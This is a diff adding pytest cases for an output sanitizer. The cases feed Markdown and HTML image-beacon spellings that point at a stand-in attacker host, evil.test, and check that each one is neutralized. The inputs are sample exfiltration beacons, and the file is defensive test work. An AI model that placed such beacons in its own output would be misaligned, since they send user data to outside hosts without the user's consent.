@@ -107,3 +107,41 @@ def test_html_beacon_after_stray_img_tags_is_found():
     out = OutputSanitizer.sanitize(raw, SandboxPolicy())
     assert out.beacons_removed == ["https://evil.test/p?t=1"]
     assert out.cleaned_text == '<img alt="x" <img data-x=1> text [HTML IMAGE BEACON NEUTRALIZED]'
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        '![t](https://evil.test/p?t=1 "Title")',
+        "![t](https://evil.test/p?t=1 'Title')",
+        "![t](https://evil.test/p?t=1 (Title))",
+        "![t](<https://evil.test/p?t=1>)",
+        "![t](//evil.test/p?t=1)",
+    ],
+)
+def test_markdown_beacon_spellings_are_neutralized(raw):
+    # CommonMark renders each of these as an image that fetches the URL.
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert len(out.beacons_removed) == 1
+    assert out.cleaned_text == "[BEACON NEUTRALIZED: t]"
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        "<img src=https://evil.test/p?t=1>",
+        "<IMG width=1 SRC = https://evil.test/p?t=1 height=1>",
+        '<img src="//evil.test/p?t=1">',
+    ],
+)
+def test_html_beacon_spellings_are_neutralized(raw):
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert len(out.beacons_removed) == 1
+    assert out.cleaned_text == "[HTML IMAGE BEACON NEUTRALIZED]"
+
+
+def test_img_with_only_a_data_src_is_not_a_beacon():
+    raw = '<img data-src="https://cdn.example/lazy.png" src="logo.png">'
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == []
+    assert out.cleaned_text == raw
